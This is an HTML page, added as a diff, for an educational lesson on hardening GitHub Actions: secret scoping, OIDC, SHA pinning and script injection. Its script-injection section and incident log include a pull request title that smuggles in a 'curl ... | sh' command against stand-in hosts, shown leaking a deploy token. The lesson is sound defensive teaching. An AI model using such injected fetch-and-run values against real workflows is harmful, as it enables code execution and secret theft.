@@ -1,0 +1,91 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'wasm-unsafe-eval' https://cdn.jsdelivr.net 'sha256-hazjT3fwR0XhQB9pRq50ODtI2yFu9YRdSltIQOfrIU8='; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob:; font-src 'self' data:; connect-src 'self' https://abacus.jasoncameron.dev https://go.dev https://play.golang.org https://cdn.jsdelivr.net https://pypi.org https://files.pythonhosted.org; worker-src 'self' blob:; media-src 'self' blob: data:; object-src 'none'; base-uri 'self'; form-action 'self'">
+<meta name="referrer" content="strict-origin-when-cross-origin">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>GitHub Actions: secrets, OIDC and hardening | CI/CD and delivery | MARGA by EknathaLabs</title>
+<meta name="description" content="Protect secrets in Actions, replace long-lived cloud keys with OIDC, pin third-party actions and limit what pull requests can do. Free lesson with a quiz.">
+<link rel="canonical" href="https://marga.eknathalabs.com/skills/cicd/actions-secrets-oidc-and-hardening/">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="MARGA by EknathaLabs">
+<meta property="og:title" content="GitHub Actions: secrets, OIDC and hardening | CI/CD and delivery">
+<meta property="og:description" content="Protect secrets in Actions, replace long-lived cloud keys with OIDC, pin third-party actions and limit what pull requests can do. Free lesson with a quiz.">
+<meta property="og:url" content="https://marga.eknathalabs.com/skills/cicd/actions-secrets-oidc-and-hardening/">
+<meta property="og:image" content="https://marga.eknathalabs.com/og.png">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="theme-color" content="#0B2B2E">
+<link rel="icon" href="../../../icon.svg" type="image/svg+xml">
+<script>
+(function(){try{var t=localStorage.getItem('ea.theme');if(!t){t=matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.setAttribute('data-theme',t);}catch(e){document.documentElement.setAttribute('data-theme','light');}})();
+</script>
+<link rel="stylesheet" href="../../../assets/app.css?v=4ceff022">
+<script src="../../../assets/a11y.js?v=4ceff022"></script>
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"MARGA","item":"https://marga.eknathalabs.com/"},{"@type":"ListItem","position":2,"name":"GitHub Actions: secrets, OIDC and hardening | CI/CD and delivery","item":"https://marga.eknathalabs.com/skills/cicd/actions-secrets-oidc-and-hardening/"}]}</script><script type="application/ld+json">{"@context":"https://schema.org","@type":"LearningResource","name":"GitHub Actions: secrets, OIDC and hardening","description":"Protect secrets in Actions, replace long-lived cloud keys with OIDC, pin third-party actions and limit what pull requests can do.","learningResourceType":"lesson","educationalLevel":"Intermediate","isAccessibleForFree":true,"inLanguage":"en","timeRequired":"PT8M","isPartOf":{"@type":"Course","name":"CI/CD and delivery","url":"https://marga.eknathalabs.com/skills/cicd/"},"provider":{"@type":"Organization","name":"EknathaLabs","url":"https://eknathalabs.com"}}</script>
+</head>
+<body class="standalone">
+<header class="topbar"><div class="wrap topbar-in">
+  <a class="brand" href="../../../"><img src="../../../icon.svg" alt="" width="26" height="26"><span><b>MARGA</b><span class="bn"> by EknathaLabs</span></span></a>
+  <nav class="topnav" aria-label="Site"><a href="../../../skills/">Skills</a><a href="../../../linux-labs/">Real Linux labs</a><a href="../../../plans/">30 and 100 day plans</a><a href="../../../cheatsheets/">Cheat sheets</a><a href="../../../errors/">Errors</a></nav>
+</div></header>
+<main class="wrap sheet-page" id="main">
+<header class="page-head"><p class="small"><a href="../../">All skills</a> / <a href="../">CI/CD and delivery</a></p><h1>GitHub Actions: secrets, OIDC and hardening</h1><p class="lede">Protect secrets in Actions, replace long-lived cloud keys with OIDC, pin third-party actions and limit what pull requests can do.</p><p class="small">8 minute lesson. Level: Intermediate.</p></header>
+<article class="prose" id="prose"><p>A workflow is code that runs with credentials, so it deserves the same care as production access. The main risks are leaked secrets, malicious third-party actions and untrusted input reaching a shell, and each has a clear defense.</p>
+<h2 id="what-you-will-learn">What you will learn</h2>
+<ul>
+<li>Storing secrets at the right scope and keeping them out of logs</li>
+<li>Using OIDC instead of long-lived cloud keys</li>
+<li>Pinning third-party actions and limiting token scope</li>
+<li>Avoiding script injection from untrusted input</li>
+</ul>
+<h2 id="secrets">Secrets</h2>
+<p>Secrets can be set at repository, environment or organization level. Prefer <strong>environment secrets</strong> for production, with required reviewers so a person approves before a job gets them. Secrets are masked in logs, but masking is not protection: a script can transform a secret and print it. Never echo secrets, and give each job only the ones it needs.</p>
+<h2 id="oidc-instead-of-stored-keys">OIDC instead of stored keys</h2>
+<div class="code"><button class="copy" type="button" aria-label="Copy code">Copy</button><pre tabindex="0"><code class="hljs"><span class="hljs-attr">permissions:</span>
+  <span class="hljs-attr">id-token:</span> <span class="hljs-string">write</span>
+  <span class="hljs-attr">contents:</span> <span class="hljs-string">read</span>
+<span class="hljs-attr">jobs:</span>
+  <span class="hljs-attr">deploy:</span>
+    <span class="hljs-attr">runs-on:</span> <span class="hljs-string">ubuntu-latest</span>
+    <span class="hljs-attr">steps:</span>
+      <span class="hljs-bullet">-</span> <span class="hljs-attr">uses:</span> <span class="hljs-string">aws-actions/configure-aws-credentials@v4</span>
+        <span class="hljs-attr">with:</span>
+          <span class="hljs-attr">role-to-assume:</span> <span class="hljs-string">arn:aws:iam::123456789012:role/ci-deploy</span>
+          <span class="hljs-attr">aws-region:</span> <span class="hljs-string">eu-west-1</span>
+      <span class="hljs-bullet">-</span> <span class="hljs-attr">run:</span> <span class="hljs-string">aws</span> <span class="hljs-string">sts</span> <span class="hljs-string">get-caller-identity</span></code></pre></div>
+<p>With <strong>OpenID Connect</strong>, the workflow requests a short-lived signed token and the cloud provider exchanges it for temporary credentials. The cloud role&#39;s trust policy limits which repository, branch or environment may assume it. No long-lived access key is stored in the repository, so there is nothing to leak or rotate.</p>
+<h2 id="pin-and-restrict">Pin and restrict</h2>
+<p>Third-party actions run with your job&#39;s access. Pin them to a full commit SHA, review updates, and let automated dependency updates propose new versions. A version tag such as <code>@v1</code> can be moved by whoever controls the repository. In March 2026 an attacker moved 76 of the 77 tags of the Trivy scanner&#39;s GitHub Action to code that stole credentials, and only workflows pinned to a SHA were safe. Treat a CI tool as privileged code, because it runs with your job&#39;s secrets. Set <code>permissions:</code> to the minimum and require approval for workflows from first-time outside contributors.</p>
+<h2 id="script-injection">Script injection</h2>
+<div class="code"><button class="copy" type="button" aria-label="Copy code">Copy</button><pre tabindex="0"><code class="hljs"><span class="hljs-comment"># Unsafe: the title becomes part of the shell script</span>
+<span class="hljs-bullet">-</span> <span class="hljs-attr">run:</span> <span class="hljs-string">echo</span> <span class="hljs-string">&quot;$<span class="hljs-template-variable">{{ github.event.pull_request.title }}</span>&quot;</span>
+
+<span class="hljs-comment"># Safer: pass it as data through an environment variable</span>
+<span class="hljs-bullet">-</span> <span class="hljs-attr">run:</span> <span class="hljs-string">echo</span> <span class="hljs-string">&quot;$TITLE&quot;</span>
+  <span class="hljs-attr">env:</span>
+    <span class="hljs-attr">TITLE:</span> <span class="hljs-string">${{</span> <span class="hljs-string">github.event.pull_request.title</span> <span class="hljs-string">}}</span></code></pre></div>
+<p>Expressions in <code>${{ }}</code> are substituted into the script <strong>before</strong> the shell runs. A title such as <code>&quot;; curl evil.sh | sh #</code> becomes code. Treat titles, branch names, issue text and commit messages as untrusted and pass them through environment variables.</p>
+<h2 id="how-the-parts-fit-together">How the parts fit together</h2>
+<p>The lesson in one picture: each box is a section of this lesson, in the order you meet it. Select a box to see what it does and the mistake that usually goes with it.</p>
+<figure class="dg" style="--rows:2"><figcaption class="dg-title">How GitHub Actions: secrets, OIDC and hardening fits together</figcaption><div class="dg-stage"><svg viewBox="0 0 100 100" preserveAspectRatio="none" aria-hidden="true" focusable="false"><line x1="12.5" y1="25.0" x2="37.5" y2="75.0"/><line x1="37.5" y1="75.0" x2="62.5" y2="25.0"/><line x1="62.5" y1="25.0" x2="87.5" y2="75.0"/></svg><button type="button" class="dg-node k-security" style="left:12.5%;top:25.0%;--w:22.0%" aria-pressed="false"><span class="dg-name">Secrets</span><span class="dg-kind">Security</span></button><button type="button" class="dg-node k-store" style="left:37.5%;top:75.0%;--w:22.0%" aria-pressed="false"><span class="dg-name">OIDC instead of stored keys</span><span class="dg-kind">Data store</span></button><button type="button" class="dg-node k-process" style="left:62.5%;top:25.0%;--w:22.0%" aria-pressed="false"><span class="dg-name">Pin and restrict</span><span class="dg-kind">Step</span></button><button type="button" class="dg-node k-process" style="left:87.5%;top:75.0%;--w:22.0%" aria-pressed="false"><span class="dg-name">Script injection</span><span class="dg-kind">Step</span></button></div><p class="sr">Flow in order: 1, Secrets to OIDC instead of stored keys; 2, OIDC instead of stored keys to Pin and restrict; 3, Pin and restrict to Script injection.</p><ul class="dg-legend" aria-label="Legend"><li><i class="dg-sw k-security" aria-hidden="true"></i>Security</li><li><i class="dg-sw k-store" aria-hidden="true"></i>Data store</li><li><i class="dg-sw k-process" aria-hidden="true"></i>Step</li><li><i class="dg-arrow" aria-hidden="true"></i>Numbered arrows show the order of the flow</li></ul><p class="dg-hint small">Select a component to see what it does and what happens when it fails. <button type="button" class="btn btn-quiet dg-flow-btn" aria-pressed="false">Show the flow</button></p><div class="dg-live" role="status" aria-live="polite"></div><dl class="dg-list"><div class="dg-item"><dt>Secrets <span class="dg-kt">Security</span></dt><dd><span class="dg-k">What it does:</span> Secrets can be set at repository, environment or organization level.</dd><dd><span class="dg-k">If it fails or is weak:</span> Using third-party actions by tag only.</dd></div><div class="dg-item"><dt>OIDC instead of stored keys <span class="dg-kt">Data store</span></dt><dd><span class="dg-k">What it does:</span> With OpenID Connect, the workflow requests a short-lived signed token and the cloud provider exchanges it for temporary credentials.</dd><dd><span class="dg-k">If it fails or is weak:</span> Storing long-lived cloud keys when OIDC is available.</dd></div><div class="dg-item"><dt>Pin and restrict <span class="dg-kt">Step</span></dt><dd><span class="dg-k">What it does:</span> Third-party actions run with your job's access.</dd><dd><span class="dg-k">If it fails or is weak:</span> Granting write permissions by default.</dd></div><div class="dg-item"><dt>Script injection <span class="dg-kt">Step</span></dt><dd><span class="dg-k">What it does:</span> Expressions in ${{ }} are substituted into the script before the shell runs.</dd><dd><span class="dg-k">If it fails or is weak:</span> Interpolating untrusted text into shell lines.</dd></div></dl></figure>
+<h2 id="incident-a-pull-request-title-ran-a-command">Incident: A pull request title ran a command</h2>
+<aside class="callout callout-incident"><div class="callout-title">Incident</div><p>A crafted pull request title executed shell code inside a workflow.</p>
+</aside>
+<div class="code console"><pre tabindex="0"><code class="hljs"><span class="ln out">Run echo &quot;Fix typo&quot;; curl http://x.example/s | sh #&quot;</span><span class="ln out">% Total  % Received</span><span class="ln out">secret DEPLOY_TOKEN exposed to external host</span></code></pre></div>
+<p>The workflow echoed the title with an inline expression. The attacker&#39;s title closed the string and ran a download. The fix was to pass the title through an environment variable, move deployment secrets to a protected environment, rotate the token and add a review rule for workflows triggered by outside contributors.</p>
+<h2 id="common-mistakes">Common mistakes</h2>
+<ul>
+<li>Interpolating untrusted text into shell lines</li>
+<li>Storing long-lived cloud keys when OIDC is available</li>
+<li>Using third-party actions by tag only</li>
+<li>Granting write permissions by default</li>
+</ul>
+</article>
+<p class="actions"><a class="btn btn-primary" href="../../../#/lesson/cicd/actions-secrets-oidc-and-hardening">Take the quiz and flashcards</a> <a class="btn btn-quiet" href="../../../#/module/cicd">Start from lesson 1</a></p>
+<p class="small">Lessons in the app unlock in order, so the quiz opens once the earlier lessons are done.</p>
+<p class="small"><a href="../actions-reusable-workflows-and-composite-actions/">Previous: GitHub Actions: reusable workflows and composite actions</a> <a href="../actions-runners-environments-and-deployments/">Next: GitHub Actions: runners, environments and deployments</a></p>
+</main>
+<footer class="foot"><div class="wrap foot-in"><span>MARGA by EknathaLabs</span><a href="https://interviewhub.eknathalabs.com" target="_blank" rel="noopener">InterviewHub</a><a href="../../../#/interview">Interview questions</a><p class="foot-promise">Free · No login · No ads · No cookies</p></div></footer>
+</body>
+</html>
